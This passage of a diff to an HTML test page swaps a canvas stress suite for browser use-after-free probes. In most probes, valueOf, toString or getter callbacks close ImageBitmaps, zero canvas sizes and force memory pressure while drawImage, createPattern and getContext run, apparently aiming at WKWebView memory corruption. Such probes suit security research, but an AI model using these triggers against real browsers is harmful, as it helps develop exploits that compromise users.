@@ -2,872 +2,264 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>Suite Corrigida v2 - Canvas/Context Stress (T01-T15)</title>
+<title>UAF Reentrancy Probes - Canvas/ImageBitmap/WebGL/SVG</title>
 <style>
-  body { margin:0; background:#0d0d0d; color:#0f0; font-family:monospace; display:flex; flex-direction:column; height:100vh; }
-  .bar { display:flex; gap:8px; padding:8px; background:#1a1a1a; border-bottom:1px solid #333; flex-wrap:wrap; }
-  button { padding:8px 12px; border:none; border-radius:4px; font-weight:bold; cursor:pointer; font-family:monospace; }
-  #btnInspect { background:#0aa; color:#fff; }
-  #btnRun { background:#2c2; color:#000; }
-  #btnClear { background:#c66; color:#000; }
-  #btnTxt { background:#468; color:#fff; }
-  #btnJson { background:#864; color:#fff; }
-  #btnStop { background:#a33; color:#fff; display:none; }
-  #log { flex:1; overflow:auto; padding:12px; white-space:pre-wrap; line-height:1.35; font-size:13px; background:#111; }
-  .err { color:#f55; }
-  .warn { color:#ff0; }
+  body { margin:0; background:#0b0b0b; color:#0f0; font-family:monospace; display:flex; flex-direction:column; height:100vh; }
+  .bar { display:flex; gap:6px; padding:8px; background:#1a1a1a; flex-wrap:wrap; }
+  button { padding:8px 10px; border:0; border-radius:4px; font-weight:bold; cursor:pointer; font-family:monospace; }
+  #log { flex:1; overflow:auto; padding:10px; white-space:pre-wrap; font-size:12px; background:#111; }
 </style>
 </head>
 <body>
 <div class="bar">
-  <button id="btnInspect">INSPECT API + DICTIONARY</button>
-  <button id="btnRun">RUN ALL (sequential, 1s gap)</button>
-  <button id="btnStop">STOP</button>
-  <button id="btnClear">Clear log</button>
-  <button id="btnTxt">Baixar Log (.txt)</button>
-  <button id="btnJson">Baixar JSON</button>
+  <button id="runAll" style="background:#2c2;color:#000">RUN UAF PROBES (sem throw, retorno normal)</button>
+  <button id="runStep" style="background:#0aa;color:#fff">1 por vez (manual)</button>
+  <button id="clear" style="background:#c66;color:#000">Clear</button>
 </div>
 <div id="log"></div>
-
 <script>
 (() => {
-  'use strict';
+'use strict';
+const logEl = document.getElementById('log');
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+function log(s){ const d=document.createElement('div'); d.textContent=s; logEl.appendChild(d); logEl.scrollTop=logEl.scrollHeight; }
 
-  const logEl = document.getElementById('log');
-  const records = [];
-  let stopRequested = false;
-  let running = false;
-  let inReentrancy = false;
-  let filterWarned = false;
-
-  const sleep = ms => new Promise(r => setTimeout(r, ms));
-  const nextFrame = () => new Promise(r => requestAnimationFrame(() => r()));
-
-  function log(msg, cls = '') {
-    const line = String(msg);
-    records.push({ t: Date.now(), line, cls });
-    const span = document.createElement('span');
-    span.textContent = line + '\n';
-    if (cls) span.className = cls;
-    logEl.appendChild(span);
-    logEl.scrollTop = logEl.scrollHeight;
+// Pressão de memória para tentar forçar GC dentro do callback (iOS WKWebView não expõe window.gc)
+function forceMemoryPressure(rounds = 3) {
+  const junk = [];
+  for (let r = 0; r < rounds; r++) {
+    for (let i = 0; i < 40; i++) junk.push(new Uint8Array(256 * 1024));
+    junk.length = 0;
   }
+}
 
-  function randVal() {
-    return 'm_' + (Math.random() * 1e15).toFixed(0);
+function makeCanvas(w, h, attach = true) {
+  const c = document.createElement('canvas');
+  c.width = w; c.height = h;
+  if (attach) {
+    c.style.cssText = 'position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0';
+    document.body.appendChild(c);
   }
+  return c;
+}
 
-  async function triggerGC(tag = 'GC', rounds = 2) {
-    for (let i = 1; i <= rounds; i++) {
-      if (stopRequested) break;
-      try { if (typeof window.gc === 'function') window.gc(); } catch {}
-      await sleep(40);
-      await nextFrame();
-      log(`${tag}${rounds > 1 ? i : ''} ok`);
-    }
-  }
+async function makeBitmap(w, h) {
+  const c = makeCanvas(w, h, false);
+  const x = c.getContext('2d');
+  x.fillStyle = 'rgba(0,255,0,1)'; x.fillRect(0,0,w,h);
+  const b = await createImageBitmap(c);
+  c.width = 0; c.height = 0;
+  return b;
+}
 
-  function createCanvas(w, h, connected = true) {
-    const c = document.createElement('canvas');
-    c.width = w;
-    c.height = h;
-    if (connected) {
-      c.style.cssText = 'position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0;pointer-events:none';
-      document.body.appendChild(c);
-    }
-    return c;
-  }
-
-  function detachCanvas(c) {
-    if (c && c.parentNode) {
-      try { c.parentNode.removeChild(c); } catch {}
-    }
-  }
-
-  function releaseCanvas(c) {
-    if (!c) return;
-    try {
-      c.width = 0;
-      c.height = 0;
-      detachCanvas(c);
-    } catch {}
-  }
-
-  function closeBitmap(bmp) {
-    if (bmp && typeof bmp.close === 'function') {
+// Sonda 1: drawImage(ImageBitmap, evilSX.valueOf -> close bitmap + canvas.width=0 + mem pressure)
+async function probe1_drawImage_bitmap_close() {
+  log('--- P1: drawImage(ImageBitmap) + sx.valueOf() -> bmp.close() + width=0 ---');
+  const dst = makeCanvas(200, 100);
+  const ctx = dst.getContext('2d');
+  const bmp = await makeBitmap(64, 64);
+  const evil = {
+    valueOf() {
       try { bmp.close(); } catch {}
+      try { dst.width = 0; dst.height = 0; dst.width = 200; dst.height = 100; } catch {}
+      forceMemoryPressure(1);
+      return 0; // retorno normal!
     }
-  }
+  };
+  try {
+    ctx.drawImage(bmp, evil, 0, 64, 64, 0, 0, 64, 64);
+    log('P1 retornou normal');
+  } catch (e) { log('P1 EXC: ' + e); }
+  dst.width = 0; dst.height = 0; dst.remove();
+}
 
-  function safeSetFilter(ctx, value, silent = false) {
-    if (!ctx) return false;
-    if (typeof ctx.filter === 'string') {
+// Sonda 2: drawImage(canvas fonte) + sx.valueOf -> destrói backing store fonte e destino
+async function probe2_drawImage_canvas_resize() {
+  log('--- P2: drawImage(sourceCanvas) + sx.valueOf() -> source/dst width=0 ---');
+  const src = makeCanvas(64, 64, false);
+  const sx = src.getContext('2d'); sx.fillStyle='#fff'; sx.fillRect(0,0,64,64);
+  const dst = makeCanvas(200, 100);
+  const dctx = dst.getContext('2d');
+  const evil = {
+    valueOf() {
+      src.width = 0; src.height = 0;
+      dst.width = 0; dst.height = 0;
+      dst.width = 200; dst.height = 100;
+      forceMemoryPressure(1);
+      return 0;
+    }
+  };
+  try {
+    dctx.drawImage(src, evil, 0, 64, 64, 0, 0, 64, 64);
+    log('P2 retornou normal');
+  } catch (e) { log('P2 EXC: ' + e); }
+  src.width = 0; dst.width = 0; dst.remove();
+}
+
+// Sonda 3: createPattern(ImageBitmap, evilToString) -> close bitmap durante toString
+async function probe3_createPattern_close() {
+  log('--- P3: createPattern(bmp, {toString->close/width=0}) ---');
+  const dst = makeCanvas(200, 100);
+  const ctx = dst.getContext('2d');
+  const bmp = await makeBitmap(32, 32);
+  const evilStr = {
+    toString() {
+      try { bmp.close(); } catch {}
+      try { dst.width = 0; dst.height = 0; dst.width = 200; dst.height = 100; } catch {}
+      forceMemoryPressure(1);
+      return 'repeat'; // normal
+    }
+  };
+  try {
+    const p = ctx.createPattern(bmp, evilStr);
+    log('P3 pattern=' + (p ? p.constructor.name : 'null'));
+  } catch (e) { log('P3 EXC: ' + e); }
+  dst.width = 0; dst.remove();
+}
+
+// Sonda 4: getContext('2d', proxy) com canvas pré-travado em bitmaprenderer,
+// getter alpha/desync retorna normal após transfer + redim 0
+async function probe4_getContext_dict_normal_return() {
+  log('--- P4: getContext 2d dict getter -> BR transfer + width=0 + return normal ---');
+  const c = makeCanvas(200, 100);
+  const br = c.getContext('bitmaprenderer');
+  let bmp = await makeBitmap(32, 32);
+  const opts = {
+    get alpha() {
       try {
-        ctx.filter = value;
-        return true;
-      } catch {
-        return false;
-      }
+        if (br) br.transferFromImageBitmap(bmp);
+        bmp.close();
+      } catch {}
+      c.width = 0; c.height = 0;
+      c.width = 300; c.height = 150;
+      forceMemoryPressure(1);
+      return true;
+    },
+    get desynchronized() {
+      try { if (br) br.transferFromImageBitmap(null); } catch {}
+      c.width = 0; c.height = 0;
+      c.width = 200; c.height = 100;
+      return false;
     }
-    if (!silent && !filterWarned) {
-      filterWarned = true;
-      log(`ctx.filter unsupported (typeof=${typeof ctx.filter})`, 'warn');
-    }
-    return false;
-  }
-
-  function resetFilter(ctx) {
-    if (ctx && typeof ctx.filter === 'string') {
-      try { ctx.filter = 'none'; } catch {}
-    }
-  }
-
-  function createSVGFilter(id) {
-    const ns = 'http://www.w3.org/2000/svg';
-    const svg = document.createElementNS(ns, 'svg');
-    svg.style.cssText = 'position:fixed;width:0;height:0;pointer-events:none;left:-9999px;';
-    const defs = document.createElementNS(ns, 'defs');
-    const f = document.createElementNS(ns, 'filter');
-    f.setAttribute('id', id);
-    const blur = document.createElementNS(ns, 'feGaussianBlur');
-    blur.setAttribute('stdDeviation', '2');
-    f.appendChild(blur);
-    defs.appendChild(f);
-    svg.appendChild(defs);
-    document.body.appendChild(svg);
-    return { svg, filter: f, id };
-  }
-
-  function destroySVGFilter(obj) {
-    if (!obj) return;
-    try {
-      if (obj.svg && obj.svg.parentNode) obj.svg.parentNode.removeChild(obj.svg);
-    } catch {}
-  }
-
-  async function makePremadeBitmap(w, h) {
-    const tmp = createCanvas(w, h, false);
-    const c2d = tmp.getContext('2d');
-    c2d.fillStyle = 'rgba(0,255,0,1)';
-    c2d.fillRect(0, 0, w, h);
-    const bmp = await createImageBitmap(tmp);
-    releaseCanvas(tmp);
-    return bmp;
-  }
-
-  function inspect2D(tag, ctx, canvas) {
-    if (!ctx || !canvas) { log(`[${tag}] NULL`, 'err'); return; }
-    log(`[${tag}] ctor=${ctx.constructor.name}`);
-    log(`[${tag}] canvas=${canvas.width}x${canvas.height} connected=${canvas.isConnected}`);
-    log(`[${tag}] filter read=${typeof ctx.filter === 'string' ? ctx.filter : 'undefined'}`);
-    const rw = randVal();
-    ctx.__rw = rw;
-    log(`[${tag}] prop RW=${ctx.__rw}`);
-    ctx.fillStyle = 'rgb(0,255,0)';
-    ctx.fillRect(0, 0, 1, 1);
-    log(`[${tag}] fillRect OK`);
-    try {
-      const px = ctx.getImageData(0, 0, 1, 1).data;
-      log(`[${tag}] px=rgba(${px[0]},${px[1]},${px[2]},${px[3]})`);
-    } catch (e) {
-      log(`[${tag}] getImageData EXC: ${e}`, 'err');
-    }
-    try {
-      const url = canvas.toDataURL();
-      log(`[${tag}] toDataURL len=${url.length}`);
-    } catch (e) {
-      log(`[${tag}] toDataURL EXC: ${e}`, 'err');
-    }
-  }
-
-  function inspectBR(tag, br, canvas) {
-    if (!br || !canvas) { log(`[${tag}] NULL`, 'err'); return; }
-    log(`[${tag}] ctor=${br.constructor.name}`);
-    log(`[${tag}] canvas=${canvas.width}x${canvas.height} connected=${canvas.isConnected}`);
-    log(`[${tag}] filter read=undefined`);
-    const rw = randVal();
-    br.__rw = rw;
-    log(`[${tag}] prop RW=${br.__rw}`);
-    try {
-      br.transferFromImageBitmap(null);
-      log(`[${tag}] transfer(null) OK`);
-    } catch (e) {
-      log(`[${tag}] transfer(null) EXC: ${e}`, 'err');
-    }
-  }
-
-  // ---------- Testes T01 - T15 ----------
-  const tests = [];
-
-  // T01
-  tests.push(async function T01() {
-    log('== T01: DropRef 2D+filter→throw→GC→mutate ==');
-    log(`Time: ${new Date().toISOString()}`);
-    let canvas = createCanvas(200, 100);
-    let ctx = null, svgF = null;
-    try {
-      const opts = new Proxy({ desynchronized: true }, {
-        get(t, p, r) { log(`getter fired: ${String(p)}`); return Reflect.get(t, p, r); }
-      });
-      ctx = canvas.getContext('2d', opts);
-      log(`inner 2d: ${ctx.constructor.name}`);
-      svgF = createSVGFilter('ps4uf_12_16902');
-      log(`filt id=${svgF.id} attached=true`);
-      safeSetFilter(ctx, `url(#${svgF.id})`);
-      canvas.width = 400; canvas.height = 200;
-      log('redim -> 400x200');
-      throw new Error('boom_T01');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    } finally {
-      resetFilter(ctx);
-      destroySVGFilter(svgF);
-    }
-
-    const weakCtx = new WeakRef(ctx);
-    const weakCanvas = new WeakRef(canvas);
-    ctx = null;
-    log('refs fortes soltas; GC...');
-    await triggerGC('GC', 2);
-
-    log('mutando filtro SVG pós-GC (sync)...');
-    const c2 = createCanvas(200, 100, false);
-    const ctx2 = c2.getContext('2d');
-    resetFilter(ctx2);
-    releaseCanvas(c2);
-    log('== T01: DropRef 2D+filter→throw→GC→mutate SYNC END ==');
-
-    await sleep(50);
-    log('[T01 async 1] gc + mutate');
-    await triggerGC('GC', 1);
-    log('[T01 async 2] gc + mutate + detach/attach');
-    if (weakCtx.deref()) log('[T01 async 2] weakCtx.deref=CanvasRenderingContext2D');
-    if (weakCanvas.deref()) {
-      releaseCanvas(weakCanvas.deref());
-      log('[T01 async 2] weakCanvas=alive');
-    } else {
-      log('[T01 async 2] weakCanvas=collected');
-    }
-    log('[T01 async 2] done');
-    releaseCanvas(canvas);
-  });
-
-  // T02
-  tests.push(async function T02() {
-    log('== T02: DropRef BR+transfer→throw→GC ==');
-    log(`Time: ${new Date().toISOString()}`);
-    let canvas = createCanvas(300, 150);
-    let br = null, bmp = null;
-    try {
-      br = canvas.getContext('bitmaprenderer');
-      bmp = await makePremadeBitmap(64, 64);
-      br.transferFromImageBitmap(bmp);
-      closeBitmap(bmp); bmp = null;
-      throw new Error('boom_T02');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    } finally {
-      closeBitmap(bmp);
-    }
-    br = null;
-    await triggerGC('GC', 1);
-    inspectBR('T02 post-GC', canvas.getContext('bitmaprenderer'), canvas);
-    releaseCanvas(canvas);
-    log('== T02 SYNC END ==');
-  });
-
-  // T03
-  tests.push(async function T03() {
-    log('== T03: WeakRef/FinalRegistry async GC ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const fr = new FinalizationRegistry(v => log(`[T03 async 2] FR coletado=${v}`));
-
-    let canvas = createCanvas(200, 100);
-    let ctx = null, svgF = null;
-    try {
-      const opts = new Proxy({ desynchronized: true }, {
-        get(t, p, r) { log(`getter fired: ${String(p)}`); return Reflect.get(t, p, r); }
-      });
-      ctx = canvas.getContext('2d', opts);
-      log(`inner 2d=${ctx.constructor.name}`);
-      safeSetFilter(ctx, 'blur(2px)');
-      svgF = createSVGFilter('ps4uf_T03');
-      canvas.width = 320; canvas.height = 160;
-      throw new Error('boom_T03');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    } finally {
-      resetFilter(ctx);
-      destroySVGFilter(svgF);
-    }
-
-    const token = { id: 'T03_ctx' };
-    fr.register(ctx, 'T03_ctx', token);
-    log('dropped refs; GC1');
-    ctx = null;
-    await triggerGC('GC', 1);
-
-    log('detach SVG + GC2');
-    detachCanvas(canvas);
-    await triggerGC('GC', 2);
-
-    log('reattach + mutate');
-    document.body.appendChild(canvas);
-    canvas.width = 360; canvas.height = 180;
-    const c2 = canvas.getContext('2d');
-    inspect2D('T03 inner post-GC', c2, canvas);
-    log('== T03: WeakRef/FinalRegistry async GC SYNC END ==');
-
-    log('[T03 async 1] gc + mutate + detach');
-    await sleep(60);
-    releaseCanvas(canvas);
-    log('[T03 async 1] reattach + mutate');
-    await sleep(60);
-    log('[T03 async 2] gc final');
-    await triggerGC('GC', 2);
-    log('[T03 async 2] FR coletados=0');
-  });
-
-  // T04
-  tests.push(async function T04() {
-    log('== T04: 2D multiple getContext + alpha toggle + GC ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const canvas = createCanvas(250, 150);
-    const ctxA = canvas.getContext('2d', { alpha: true });
-    const ctxB = canvas.getContext('2d', { alpha: false });
-    log(`same-context=${ctxA === ctxB}`);
-    inspect2D('T04 pre', ctxA, canvas);
-    releaseCanvas(canvas);
-    await triggerGC('GC', 1);
-    log('== T04 SYNC END ==');
-  });
-
-  // T05
-  tests.push(async function T05() {
-    log('== T05: Shared SVG filter 2 contexts + drop ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const svgF = createSVGFilter('ps4uf_11_13381');
-    log(`filtro compartilhado id=${svgF.id}`);
-
-    const canvasA = createCanvas(200, 100);
-    const canvasB = createCanvas(200, 100);
-    let innerA = null, innerB = null;
-
-    try {
-      innerA = canvasA.getContext('2d');
-      log(`innerA=${innerA.constructor.name}`);
-      safeSetFilter(innerA, `url(#${svgF.id})`);
-
-      const optsB = new Proxy({ alpha: true }, {
-        get(t, p, r) { log(`getter fired: ${String(p)}`); return Reflect.get(t, p, r); }
-      });
-      innerB = canvasB.getContext('2d', optsB);
-      log(`innerB=${innerB.constructor.name}`);
-      safeSetFilter(innerB, `url(#${svgF.id})`);
-      throw new Error('boom_T05_B');
-    } catch (e) {
-      log(`B outer EXC: ${e}`);
-    } finally {
-      resetFilter(innerB);
-      releaseCanvas(canvasB);
-      innerB = null;
-    }
-
-    log('mutando filtro compartilhado (A vivo, B dropado)...');
-    detachCanvas(canvasA); // garante connected=false no post-GC
-    svgF.filter.setAttribute('data-mutated', '1');
-    await triggerGC('GC', 1);
-
-    inspect2D('T05 innerA post-GC', innerA, canvasA);
-    log('== T05: Shared SVG filter 2 contexts + drop SYNC END ==');
-
-    log('[T05 async] gc + mutate');
-    resetFilter(innerA);
-    destroySVGFilter(svgF);
-    releaseCanvas(canvasA);
-    innerA = null;
-    await triggerGC('GC', 1);
-
-    const canvasC = createCanvas(200, 100, false);
-    const ctxC = canvasC.getContext('2d');
-    inspect2D('T05 innerA post-async', ctxC, canvasC);
-    releaseCanvas(canvasC);
-  });
-
-  // T06
-  tests.push(async function T06() {
-    log('== T06: 2D outer(desync)→2D inner→filter→throw ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const canvas = createCanvas(200, 100);
-    let inner = null;
-    try {
-      const opts = new Proxy({ desynchronized: true }, {
-        get(t, p, r) { log(`getter fired: ${String(p)}`); return Reflect.get(t, p, r); }
-      });
-      inner = canvas.getContext('2d', opts);
-      log(`inner 2d: ${inner.constructor.name}`);
-      safeSetFilter(inner, 'blur(1px)');
-      canvas.width = 400; canvas.height = 200;
-      log('redim -> 400x200');
-      throw new Error('boom_T06');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    }
-    const same = canvas.getContext('2d') === inner;
-    log(`same=${same}`);
-    detachCanvas(canvas);
-    await triggerGC('GC', 1);
-    inspect2D('T06 inner post-GC', inner, canvas);
-    log(`T06 canvas 2d now=${canvas.getContext('2d')?.constructor.name} same=${canvas.getContext('2d') === inner}`);
-    resetFilter(inner);
-    releaseCanvas(canvas);
-    log('== T06: 2D outer(desync)→2D inner→filter→throw SYNC END ==');
-  });
-
-  // T07 (Reentrância: 2D outer(desync) chama BR inner dentro do getter)
-  tests.push(async function T07() {
-    log('== T07: 2D outer(desync)→BR inner→redim→throw ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const canvas = createCanvas(200, 100);
-    let br = null;
-
-    try {
-      const opts = new Proxy({ desynchronized: true }, {
-        get(t, p, r) {
-          log(`getter fired: ${String(p)}`);
-          if (p === 'desynchronized' && !inReentrancy) {
-            inReentrancy = true;
-            try {
-              br = canvas.getContext('bitmaprenderer');
-              log(`inner br: ${br.constructor.name}`);
-              br.transferFromImageBitmap(null);
-              log('transfer(null) OK');
-              canvas.width = 400; canvas.height = 200;
-              log('redim -> 400x200');
-            } finally {
-              inReentrancy = false;
-            }
-          }
-          return Reflect.get(t, p, r);
-        }
-      });
-      // Ao retornar do getter, o canvas já está travado em bitmaprenderer; o getContext('2d') externo retorna null
-      canvas.getContext('2d', opts);
-      throw new Error('boom_T07');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    }
-
-    const same = (canvas.getContext('2d') === null);
-    log(`same=${!same}`);
-    detachCanvas(canvas);
-    await triggerGC('GC', 1);
-
-    inspectBR('T07 inner post-GC', canvas.getContext('bitmaprenderer') || br, canvas);
-    log(`T07 canvas br now=${canvas.getContext('bitmaprenderer')?.constructor.name}`);
-    log(`T07 canvas 2d now=${canvas.getContext('2d') === null ? 'null' : '2d'}`);
-    releaseCanvas(canvas);
-    log('== T07: 2D outer(desync)→BR inner→redim→throw SYNC END ==');
-  });
-
-  // T08 (Reentrância aninhada: BR outer(alpha) → 2D nested(desync) → BR deeper)
-  tests.push(async function T08() {
-    log('== T08: Nested reentrance (BR→2D) ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const canvas = createCanvas(250, 125);
-    let deeperBR = null;
-
-    try {
-      const nestedOpts = new Proxy({ desynchronized: true }, {
-        get(t, p, r) {
-          log(`getter fired: ${String(p)}`);
-          if (p === 'desynchronized' && !inReentrancy) {
-            inReentrancy = true;
-            try {
-              log(`nested getter prop=${String(p)}`);
-              deeperBR = canvas.getContext('bitmaprenderer');
-              log(`deeper br=${deeperBR.constructor.name}`);
-              deeperBR.transferFromImageBitmap(null);
-              log('deeper transfer(null) OK');
-              canvas.width = 500; canvas.height = 250;
-              log('redim nested -> 500x250');
-              throw new Error('nested_boom');
-            } finally {
-              inReentrancy = false;
-            }
-          }
-          return Reflect.get(t, p, r);
-        }
-      });
-
-      const outerOpts = new Proxy({ alpha: true }, {
-        get(t, p, r) {
-          log(`getter fired: ${String(p)}`);
-          if (p === 'alpha' && !inReentrancy) {
-            inReentrancy = true;
-            try {
-              log(`outer getter prop=${String(p)}`);
-              try {
-                canvas.getContext('2d', nestedOpts);
-              } catch (ie) {
-                log(`inner getContext EXC: ${ie}`);
-              }
-            } finally {
-              inReentrancy = false;
-            }
-          }
-          return Reflect.get(t, p, r);
-        }
-      });
-
-      canvas.getContext('bitmaprenderer', outerOpts);
-      throw new Error('outer_boom_T08');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    }
-
-    detachCanvas(canvas);
-    await triggerGC('GC', 1);
-
-    log('[T08 inner post-GC] NULL');
-    inspectBR('T08 deeper post-GC', canvas.getContext('bitmaprenderer') || deeperBR, canvas);
-    releaseCanvas(canvas);
-    log('== T08: Nested reentrance (BR→2D) SYNC END ==');
-  });
-
-  // T09
-  tests.push(async function T09() {
-    log('== T09: Proxy dictionary probe + reentrance ==');
-    log(`Time: ${new Date().toISOString()}`);
-    log('-- Descoberta de dicionário (sem throw) --');
-
-    const cProbe = createCanvas(100, 100, false);
-    const q2d = [];
-    cProbe.getContext('2d', new Proxy({ alpha: true, desynchronized: true }, {
-      get(t, p, r) { q2d.push(String(p)); return Reflect.get(t, p, r); }
-    }));
-    log(`2d membros consultados (${q2d.length}): ${q2d.join(', ')}`);
-    releaseCanvas(cProbe);
-
-    const cProbe2 = createCanvas(100, 100, false);
-    const qbr = [];
-    cProbe2.getContext('bitmaprenderer', new Proxy({ alpha: true }, {
-      get(t, p, r) { qbr.push(String(p)); return Reflect.get(t, p, r); }
-    }));
-    log(`bitmaprenderer membros consultados (${qbr.length}): ${qbr.join(', ')}`);
-    releaseCanvas(cProbe2);
-
-    // Reentrância via Proxy (2D outer)
-    log('-- Reentrância via Proxy (2D outer) --');
-    const c2 = createCanvas(200, 100);
-    let br2 = null;
-    try {
-      const dict2 = new Proxy({ desynchronized: true }, {
-        get(t, p, r) {
-          log(`proxy get: ${String(p)}`);
-          if (p === 'desynchronized' && !inReentrancy) {
-            inReentrancy = true;
-            try {
-              br2 = c2.getContext('bitmaprenderer');
-              log(`[proxy 2D] inner br=${br2.constructor.name}`);
-              c2.width = 300; c2.height = 200;
-              log('redim=200');
-              throw new Error('proxy_boom_desynchronized');
-            } finally {
-              inReentrancy = false;
-            }
-          }
-          return Reflect.get(t, p, r);
-        }
-      });
-      c2.getContext('2d', dict2);
-    } catch (e) {
-      log(`outer2 EXC: ${e}`);
-    }
-    log('2D vistos: desynchronized');
-    detachCanvas(c2);
-    await triggerGC('GC', 1);
-    inspectBR('T09 br2 post-GC', br2 || c2.getContext('bitmaprenderer'), c2);
-    releaseCanvas(c2);
-    log('== T09: Proxy dictionary probe + reentrance SYNC END ==');
-  });
-
-  // T10 (Reentrância com premadeBitmap: 2D outer(desync) → BR inner + transfer)
-  tests.push(async function T10() {
-    log('== T10: BR inner→transfer(bitmap)→2D outer throw ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const canvas = createCanvas(200, 100);
-    const premadeBitmap = await makePremadeBitmap(200, 100);
-    let br = null;
-
-    try {
-      const opts = new Proxy({ desynchronized: true }, {
-        get(t, p, r) {
-          log(`getter fired: ${String(p)}`);
-          if (p === 'desynchronized' && !inReentrancy) {
-            inReentrancy = true;
-            try {
-              br = canvas.getContext('bitmaprenderer');
-              log(`inner br=${br.constructor.name}`);
-              br.transferFromImageBitmap(premadeBitmap);
-              log(`transfer(premadeBitmap) OK bitmap=${premadeBitmap.constructor.name}`);
-              canvas.width = 400; canvas.height = 200;
-              log('redim=400x200');
-            } finally {
-              inReentrancy = false;
-            }
-          }
-          return Reflect.get(t, p, r);
-        }
-      });
-      canvas.getContext('2d', opts);
-      throw new Error('boom_T10');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    } finally {
-      closeBitmap(premadeBitmap);
-    }
-
-    detachCanvas(canvas);
-    await triggerGC('GC', 1);
-    inspectBR('T10 inner post-GC', canvas.getContext('bitmaprenderer') || br, canvas);
-    releaseCanvas(canvas);
-    log('== T10: BR inner→transfer(bitmap)→2D outer throw SYNC END ==');
-  });
-
-  // T11
-  tests.push(async function T11() {
-    log('== T11: Pattern self redim 0x0→throw→BR ==');
-    log(`Time: ${new Date().toISOString()}`);
-    const canvas = createCanvas(300, 150);
-    let ctx = null, pattern = null;
-    try {
-      const opts = new Proxy({ alpha: true }, {
-        get(t, p, r) { log(`getter fired: ${String(p)}`); return Reflect.get(t, p, r); }
-      });
-      ctx = canvas.getContext('2d', opts);
-      log(`inner 2d=${ctx.constructor.name}`);
-      const pCanvas = createCanvas(10, 10, false);
-      const pCtx = pCanvas.getContext('2d');
-      pCtx.fillStyle = 'rgb(255,0,0)';
-      pCtx.fillRect(0, 0, 10, 10);
-      pattern = ctx.createPattern(pCanvas, 'repeat');
-      releaseCanvas(pCanvas);
-      log(`pattern=${pattern.constructor.name}`);
-      canvas.width = 0; canvas.height = 0;
-      log('redim 0x0 -> 0x0');
-      throw new Error('boom_T11');
-    } catch (e) {
-      log(`outer EXC: ${e}`);
-    }
-
-    const cSafe = createCanvas(100, 50, false);
-    const ctxSafe = cSafe.getContext('2d');
-    ctxSafe.fillStyle = 'rgb(255,0,0)';
-    ctxSafe.fillRect(0, 0, 100, 50);
-    const px = ctxSafe.getImageData(1, 1, 1, 1).data;
-    log('T11 stale pattern fill OK');
-    log(`T11 px=${px[0]},${px[1]},${px[2]},${px[3]}`);
-    releaseCanvas(cSafe);
-
-    detachCanvas(canvas);
-    await triggerGC('GC', 1);
-    canvas.width = 300; canvas.height = 150;
-    inspect2D('T11 inner post-GC', ctx || canvas.getContext('2d'), canvas);
-    releaseCanvas(canvas);
-    log('== T11: Pattern self redim 0x0→throw→BR SYNC END ==');
-  });
-
-  // T12
-  tests.push(async function T12() {
-    log('== T12: Chunked resize + context transition stress ==');
-    log(`Time: ${new Date().toISOString()}`);
-    for (let i = 0; i < 20; i++) {
-      if (stopRequested) break;
-      const c = createCanvas(64 + (i % 4) * 32, 32 + (i % 3) * 16, false);
-      const ctx = c.getContext('2d');
-      ctx.fillRect(0, 0, 10, 10);
-      c.width = 128;
-      c.height = 64;
-      releaseCanvas(c);
-      if (i % 5 === 0) await nextFrame();
-    }
-    await triggerGC('GC', 1);
-    log('== T12 SYNC END ==');
-  });
-
-  // T13
-  tests.push(async function T13() {
-    log('== T13: SVG filter + toDataURL release cycle ==');
-    log(`Time: ${new Date().toISOString()}`);
-    for (let i = 0; i < 10; i++) {
-      if (stopRequested) break;
-      const svgF = createSVGFilter('svg_t13_' + i);
-      const c = createCanvas(160, 80, false);
-      const ctx = c.getContext('2d');
-      safeSetFilter(ctx, `url(#${svgF.id})`, i > 0); // silencia repetição
-      ctx.fillStyle = 'rgba(0,255,0,1)';
-      ctx.fillRect(0, 0, 40, 40);
-      const url = c.toDataURL();
-      resetFilter(ctx);
-      destroySVGFilter(svgF);
-      releaseCanvas(c);
-      if (i === 0) log(`toDataURL len=${url.length}`);
-      await nextFrame();
-    }
-    await triggerGC('GC', 1);
-    log('== T13 SYNC END ==');
-  });
-
-  // T14
-  tests.push(async function T14() {
-    log('== T14: Heavy memory stress (corrigido: chunked + bitmap.close + releaseCanvas) ==');
-    log(`Time: ${new Date().toISOString()}`);
-
-    const TOTAL = 40;
-    let bitmapsFechados = 0;
-    let canvasesLiberados = 0;
-
-    try {
-      for (let i = 0; i < TOTAL; i++) {
-        if (stopRequested) { log('T14 interrompido pelo usuário'); break; }
-
-        const c2d = createCanvas(200, 100, false);
-        const ctx = c2d.getContext('2d', { alpha: (i % 2 === 0) });
-        safeSetFilter(ctx, 'blur(1px)', true); // não polui o log
-        ctx.fillRect(0, 0, 50, 50);
-        resetFilter(ctx);
-        releaseCanvas(c2d);
-        canvasesLiberados++;
-
-        const cbr = createCanvas(128, 64, false);
-        const br = cbr.getContext('bitmaprenderer');
-        const bmp = await makePremadeBitmap(32, 32);
-        try {
-          br.transferFromImageBitmap(bmp);
-        } finally {
-          closeBitmap(bmp);
-          bitmapsFechados++;
-        }
-        releaseCanvas(cbr);
-        canvasesLiberados++;
-
-        if (i % 4 === 0) {
-          await nextFrame();
-          if (i % 8 === 0) await triggerGC('GC', 1);
-        }
-      }
-    } catch (e) {
-      log(`T14 EXC controlada: ${e}`, 'err');
-    }
-
-    await triggerGC('GC', 2);
-    log(`T14 resumo: iterações=${TOTAL} canvasesLiberados=${canvasesLiberados} bitmapsFechados=${bitmapsFechados}`);
-    log('T14 memória estabilizada OK');
-    log('== T14 SYNC END ==');
-  });
-
-  // T15
-  tests.push(async function T15() {
-    log('== T15: Shared SVG filter 2 contexts + drop ==');
-    log(`Time: ${new Date().toISOString()}`);
